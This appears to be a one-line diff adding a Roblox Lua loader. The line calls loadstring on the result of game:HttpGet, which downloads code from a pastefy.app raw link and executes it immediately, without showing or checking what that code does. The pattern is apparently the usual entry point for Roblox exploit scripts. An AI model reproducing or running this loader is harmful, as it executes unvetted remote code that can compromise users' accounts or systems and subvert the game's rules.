@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://pastefy.app/h1T6iCBV/raw"))()
